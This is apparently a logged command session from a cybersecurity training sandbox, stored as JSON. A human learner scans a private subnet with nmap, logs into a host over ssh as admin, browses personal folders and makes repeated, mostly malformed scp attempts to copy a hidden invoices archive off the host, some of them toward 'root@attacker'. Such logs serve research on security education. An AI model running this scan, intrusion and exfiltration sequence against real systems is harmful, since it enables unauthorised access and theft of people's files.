@@ -1,0 +1,443 @@
+{
+ "session_id": "svabensky-Junior_hacker_adaptive_2021-05-25_sandbox-37-0",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1621931830.102,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "ls",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "cd hacking",
+   "t_start": 66.96300005912781,
+   "t_enter": 66.96300005912781,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "ls",
+   "t_start": 70.2170000076294,
+   "t_enter": 70.2170000076294,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "nmap",
+   "t_start": 249.90499997138977,
+   "t_enter": 249.90499997138977,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "nmap -sL",
+   "t_start": 278.1870000362396,
+   "t_enter": 278.1870000362396,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "nmap 10.1.26.0/24",
+   "t_start": 430.27800011634827,
+   "t_enter": 430.27800011634827,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 6,
+   "text": "ssh admin@10.1.26.9",
+   "t_start": 814.9860000610352,
+   "t_enter": 814.9860000610352,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 7,
+   "text": "ls",
+   "t_start": 939.4360001087189,
+   "t_enter": 939.4360001087189,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 8,
+   "text": "cd personal/",
+   "t_start": 948.0030000209808,
+   "t_enter": 948.0030000209808,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 9,
+   "text": "ls",
+   "t_start": 952.2709999084473,
+   "t_enter": 952.2709999084473,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 10,
+   "text": "cd Croatia\\ 2019/",
+   "t_start": 964.5810000896454,
+   "t_enter": 964.5810000896454,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 11,
+   "text": "ls",
+   "t_start": 968.5269999504089,
+   "t_enter": 968.5269999504089,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 12,
+   "text": "cd ../Italy\\ 2018/",
+   "t_start": 977.1530001163483,
+   "t_enter": 977.1530001163483,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 13,
+   "text": "ls",
+   "t_start": 981.6519999504089,
+   "t_enter": 981.6519999504089,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 14,
+   "text": "cd ..",
+   "t_start": 995.8880000114441,
+   "t_enter": 995.8880000114441,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 15,
+   "text": "ls -a",
+   "t_start": 1113.0190000534058,
+   "t_enter": 1113.0190000534058,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 16,
+   "text": "scp admin@10.1.26.9:.invoices2019.zip /",
+   "t_start": 1355.3680000305176,
+   "t_enter": 1355.3680000305176,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 17,
+   "text": "scp admin@10.1.26.9:personal/.invoices2019.zip /",
+   "t_start": 1405.9260001182556,
+   "t_enter": 1405.9260001182556,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 18,
+   "text": "scp admin@10.1.26.9:personal/.invoices2019.zip /",
+   "t_start": 1568.6110000610352,
+   "t_enter": 1568.6110000610352,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 19,
+   "text": "scp admin@10.1.26.9:personal/.invoices2019.zip root@attacker/",
+   "t_start": 1707.7880001068115,
+   "t_enter": 1707.7880001068115,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 20,
+   "text": "scp root@attacker/ admin@10.1.26.9:personal/.invoices2019.zip",
+   "t_start": 1813.888000011444,
+   "t_enter": 1813.888000011444,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 21,
+   "text": "scp .invoices2019.zip root@attacker/",
+   "t_start": 1934.2290000915527,
+   "t_enter": 1934.2290000915527,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 22,
+   "text": "scp .invoices2019.zip root@10.1.26.0/24/",
+   "t_start": 2076.494999885559,
+   "t_enter": 2076.494999885559,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 23,
+   "text": "scp .invoices2019.zip root@10.1.26.0/",
+   "t_start": 2097.6470000743866,
+   "t_enter": 2097.6470000743866,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 24,
+   "text": "scp .invoices2019.zip /",
+   "t_start": 2113.0350000858307,
+   "t_enter": 2113.0350000858307,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 25,
+   "text": "scp .invoices2019.zip root@10.1.26.0:/",
+   "t_start": 2188.670000076294,
+   "t_enter": 2188.670000076294,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 26,
+   "text": "scp .invoices2019.zip root@10.1.26.0/24:/",
+   "t_start": 2201.523999929428,
+   "t_enter": 2201.523999929428,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 27,
+   "text": "scp .invoices2019.zip root@10.1.26.0:24/",
+   "t_start": 2247.420000076294,
+   "t_enter": 2247.420000076294,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 28,
+   "text": "scp -P 24  .invoices2019.zip root@10.1.26.0/",
+   "t_start": 2353.3280000686646,
+   "t_enter": 2353.3280000686646,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 29,
+   "text": "scp -P 24  .invoices2019.zip root@10.1.26.0/root/",
+   "t_start": 2370.338000059128,
+   "t_enter": 2370.338000059128,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 30,
+   "text": "scp -P 24  .invoices2019.zip root@10.1.26.0",
+   "t_start": 2389.1930000782013,
+   "t_enter": 2389.1930000782013,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 31,
+   "text": "ls",
+   "t_start": 2574.6129999160767,
+   "t_enter": 2574.6129999160767,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 32,
+   "text": "ls -a",
+   "t_start": 2590.6459999084473,
+   "t_enter": 2590.6459999084473,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 33,
+   "text": "scp -P 24  .invoices2019.zip root@10.1.26.0/",
+   "t_start": 2620.444000005722,
+   "t_enter": 2620.444000005722,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 34,
+   "text": "scp admin@10.1.26.9:/.invoices2019.zip /",
+   "t_start": 2952.8440001010895,
+   "t_enter": 2952.8440001010895,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 35,
+   "text": "scp admin@10.1.26.9:.invoices2019.zip /",
+   "t_start": 3044.805000066757,
+   "t_enter": 3044.805000066757,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 36,
+   "text": "scp admin@10.1.26.9:/personal/.invoices2019.zip /",
+   "t_start": 3071.6470000743866,
+   "t_enter": 3071.6470000743866,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 37,
+   "text": "scp admin@10.1.26.9:personal/.invoices2019.zip /",
+   "t_start": 3119.6129999160767,
+   "t_enter": 3119.6129999160767,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 38,
+   "text": "scp admin@server:personal/.invoices2019.zip /",
+   "t_start": 3266.111000061035,
+   "t_enter": 3266.111000061035,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 39,
+   "text": "scp admin@server:/home/personal/.invoices2019.zip /",
+   "t_start": 3385.8129999637604,
+   "t_enter": 3385.8129999637604,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 40,
+   "text": "pwd",
+   "t_start": 3420.71799993515,
+   "t_enter": 3420.71799993515,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 41,
+   "text": "scp admin@server:/home/admin/personal/.invoices2019.zip /",
+   "t_start": 3441.303999900818,
+   "t_enter": 3441.303999900818,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 42,
+   "text": "scp -P 24 .invoices2019.zip root@10.1.26.0:/",
+   "t_start": 3678.7009999752045,
+   "t_enter": 3678.7009999752045,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 43,
+   "text": "scp admin@10.1.26.9:~/personal/.invoices2019.zip Download/",
+   "t_start": 3881.7039999961853,
+   "t_enter": 3881.7039999961853,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 44,
+   "text": "scp admin@10.1.26.9:~/personal/.invoices2019.zip Downloads/",
+   "t_start": 3931.832000017166,
+   "t_enter": 3931.832000017166,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 45,
+   "text": "scp admin@10.1.26.9:~/personal/.invoices2019.zip /root/Downloads/",
+   "t_start": 3952.7720000743866,
+   "t_enter": 3952.7720000743866,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 46,
+   "text": "scp admin@10.1.26.9:~/personal/.invoices2019.zip Downloads/",
+   "t_start": 4114.951999902725,
+   "t_enter": 4114.951999902725,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 47,
+   "text": "scp admin@10.1.26.9:~/personal/.invoices2019.zip root/Downloads/",
+   "t_start": 4159.799999952316,
+   "t_enter": 4159.799999952316,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "human"
+}
